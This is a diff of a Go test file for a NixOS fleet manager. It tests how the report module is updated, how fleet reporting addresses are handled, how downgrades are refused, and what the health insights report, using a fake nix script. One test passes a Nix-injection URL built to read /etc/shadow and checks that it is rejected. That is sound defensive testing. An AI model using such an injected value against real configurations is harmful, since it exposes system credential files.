@@ -10,27 +10,34 @@ import (
 )
 
 // reportNix plays nix for the fleet's model: each machine's checks say whether
-// comin deploys it and which report module it loads, as named in the case.
+// comin deploys it, which report module it loads and where it reports, as
+// real Nix can: a machine without the module has no address. web and own load
+// none; old has a managed.nix too old for custom.nix; quiet loads it without
+// an address; current reports to the fleet's address; lab loads it without
+// one, its managed.json elsewhere; nocomin is not deployed by comin; broken does
+// not evaluate. $REPORT_MODULE_CURRENT replaces current's module version.
 const reportNix = `#!/bin/sh
 host=$(printf '%s\n' "$*" | sed -n 's/.* host = "\([^"]*\)";.*/\1/p')
 case "$*" in
   *" hash path "*) echo sha256-fake ;;
-  *"nixmgr:discover"*) echo '{"nixos":["web","own","old","current","nocomin"],"home":[],"darwin":[]}' ;;
+  *"nixmgr:discover"*) echo '{"nixos":["web","own","old","quiet","current","lab","nocomin","broken"],"home":[],"darwin":[]}' ;;
   *"nixmgr:host"*)
-    comin=true; module=0; version=7
+    comin=true; module=0; version=7; url=""; managed="hosts/$host/managed.json"
     case $host in
       old) version=1 ;;
-      current) module=2 ;;
+      quiet) module=2 ;;
+      current) module=${REPORT_MODULE_CURRENT:-2}; url=http://manager:8080 ;;
+      lab) module=2; managed="machines/lab/managed.json" ;;
       nocomin) comin=false ;;
+      broken) echo "error: infinite recursion encountered" >&2; exit 1 ;;
     esac
-    printf '{"toplevel":"/nix/store/%s.drv","managedFile":"hosts/%s/managed.json","managedVersion":%s,"checks":{"comin":%s,"reportModule":%s,"reportUrl":true}}\n' "$host" "$host" "$version" "$comin" "$module" ;;
+    printf '{"toplevel":"/nix/store/%s.drv","managedFile":"%s","managedVersion":%s,"checks":{"comin":%s,"reportModule":%s,"reportUrl":"%s"}}\n' "$host" "$managed" "$version" "$comin" "$module" "$url" ;;
   *"eval --json"*) echo '{}' ;;
 esac
 `
 
-// The module files are this release's; a machine comin deploys without the
-// module loads it from a new custom.nix, unless it has one of its own or no
-// managed.nix that loads it. Machines with it, or without comin, are left alone.
+// Every machine comin deploys ends up loading this release's module with the
+// address the fleet reports to, unless that needs a file of the user's.
 func TestUpdateReportModule(t *testing.T) {
 	ctx := context.Background()
 	s := NewService(newRepo(t))
@@ -38,8 +45,11 @@ func TestUpdateReportModule(t *testing.T) {
 	write(t, s.Repo, "modules/report-deployment.sh", "# an older copy\n")
 	write(t, s.Repo, "hosts/own/custom.nix", "{ }\n")
 
-	u := must[ReportModuleUpdate](t)(s.UpdateReportModule(ctx))
-	if !slices.Equal(u.Files, reportModuleFiles) || !slices.Equal(u.Machines, []string{"web"}) || !slices.Equal(u.ByHand, []string{"old", "own"}) {
+	_, err := s.UpdateReportModule(ctx, "http://evil\" + builtins.readFile /etc/shadow + \"")
+	isErr(t, err, ErrInvalid)
+	u := must[ReportModuleUpdate](t)(s.UpdateReportModule(ctx, "http://asked:9090/"))
+	if !slices.Equal(u.Files, reportModuleFiles) || !slices.Equal(u.Machines, []string{"web"}) || u.URL != "http://manager:8080" ||
+		!slices.Equal(u.Addressed, []string{"quiet", "web"}) || !slices.Equal(u.ByHand, []string{"lab", "old", "own"}) || !slices.Equal(u.NotEvaluated, []string{"broken"}) {
 		t.Fatalf("update: %+v", u)
 	}
 	for _, p := range reportModuleFiles {
@@ -53,25 +63,60 @@ func TestUpdateReportModule(t *testing.T) {
 	if want := "# Loads the deployment report module, which this machine's configuration does\n# not import. nixos-manager wrote it; modules/managed.nix loads this file.\n{\n  imports = [ ../../modules/report-deployments.nix ];\n}\n"; custom != want {
 		t.Fatalf("hosts/web/custom.nix:\n%s", custom)
 	}
+	for _, h := range []string{"web", "quiet"} {
+		v := must[ManagedView](t)(s.ManagedView(h))
+		if url := v.Settings["fleet"].(map[string]any)["deployReport"].(map[string]any)["url"]; url != "http://manager:8080" {
+			t.Errorf("%s reports to %v", h, url)
+		}
+	}
 	if c, _, _ := s.Repo.Read("hosts/own/custom.nix"); c != "{ }\n" {
 		t.Fatalf("own's custom.nix was rewritten: %q", c)
 	}
-	for _, h := range []string{"current", "nocomin", "old"} {
+	for _, h := range []string{"own", "old", "current", "lab", "nocomin"} {
+		if _, _, err := s.Repo.Read("hosts/" + h + "/managed.json"); err == nil {
+			t.Errorf("%s got a managed.json", h)
+		}
+	}
+	for _, h := range []string{"current", "nocomin", "old", "quiet", "lab"} {
 		if _, _, err := s.Repo.Read("hosts/" + h + "/custom.nix"); err == nil {
 			t.Errorf("%s got a custom.nix", h)
 		}
 	}
 
-	// Again: the files are current, and web's custom.nix is its own now.
-	if u := must[ReportModuleUpdate](t)(s.UpdateReportModule(ctx)); len(u.Files) != 0 || len(u.Machines) != 0 {
-		t.Fatalf("second update: %+v", u)
+	// A repository whose module is newer than this server's is not downgraded.
+	t.Setenv("REPORT_MODULE_CURRENT", "3")
+	write(t, s.Repo, "modules/report-deployment.sh", "# a newer copy\n")
+	_, err = s.UpdateReportModule(ctx, "")
+	isErr(t, err, ErrConflict)
+	if c, _, _ := s.Repo.Read("modules/report-deployment.sh"); c != "# a newer copy\n" {
+		t.Fatal("the newer module was replaced")
 	}
 }
 
-// Health names the machines comin deploys with an older report module or
-// none, once some machine reports; machines without comin are left out.
+// No machine reports yet: the address asked for is the one they get.
+func TestUpdateReportModuleWithTheAddressAskedFor(t *testing.T) {
+	s := NewService(newRepo(t))
+	s.Jobs.Nix = script(t, "nix", `#!/bin/sh
+case "$*" in
+  *" hash path "*) echo sha256-fake ;;
+  *"nixmgr:discover"*) echo '{"nixos":["pi"],"home":[],"darwin":[]}' ;;
+  *"nixmgr:host"*) echo '{"toplevel":"/nix/store/pi.drv","managedFile":"hosts/pi/managed.json","managedVersion":7,"checks":{"comin":true,"reportModule":2,"reportUrl":""}}' ;;
+  *"eval --json"*) echo '{}' ;;
+esac
+`)
+	if u := must[ReportModuleUpdate](t)(s.UpdateReportModule(context.Background(), "")); u.URL != "" || len(u.Addressed) != 0 {
+		t.Fatalf("without an address: %+v", u)
+	}
+	if u := must[ReportModuleUpdate](t)(s.UpdateReportModule(context.Background(), "https://manager.tail.ts.net/")); u.URL != "https://manager.tail.ts.net" || !slices.Equal(u.Addressed, []string{"pi"}) {
+		t.Fatalf("with an address: %+v", u)
+	}
+}
+
+// Health names the machines comin deploys with an older report module, none,
+// or one without an address, once some machine reports; machines without
+// comin are left out.
 func TestReportModuleInsights(t *testing.T) {
-	host := func(name string, comin bool, module int, url bool) Host {
+	host := func(name string, comin bool, module int, url string) Host {
 		return Host{Name: name, Checks: Checks{Comin: comin, ReportModule: module, ReportURL: url}}
 	}
 	ids := func(in []Insight) map[string][]string {
@@ -81,11 +126,12 @@ func TestReportModuleInsights(t *testing.T) {
 		}
 		return out
 	}
-	got := ids(reportInsights([]Host{host("a", true, 2, true), host("b", true, 1, true), host("c", true, 0, false), host("d", false, 0, false)}))
-	if len(got) != 2 || !slices.Equal(got["report-module-old"], []string{"b"}) || !slices.Equal(got["report-module-missing"], []string{"c"}) {
+	const at = "http://manager:8080"
+	got := ids(reportInsights([]Host{host("a", true, 2, at), host("b", true, 1, at), host("c", true, 0, ""), host("d", false, 0, ""), host("e", true, 2, "")}))
+	if len(got) != 3 || !slices.Equal(got["report-module-old"], []string{"b"}) || !slices.Equal(got["report-module-missing"], []string{"c"}) || !slices.Equal(got["report-no-url"], []string{"e"}) {
 		t.Fatalf("insights %v", got)
 	}
-	if got := reportInsights([]Host{host("b", true, 1, false), host("c", true, 0, false)}); len(got) != 0 {
+	if got := reportInsights([]Host{host("b", true, 1, ""), host("c", true, 0, "")}); len(got) != 0 {
 		t.Fatalf("a fleet that does not report: %+v", got)
 	}
 }
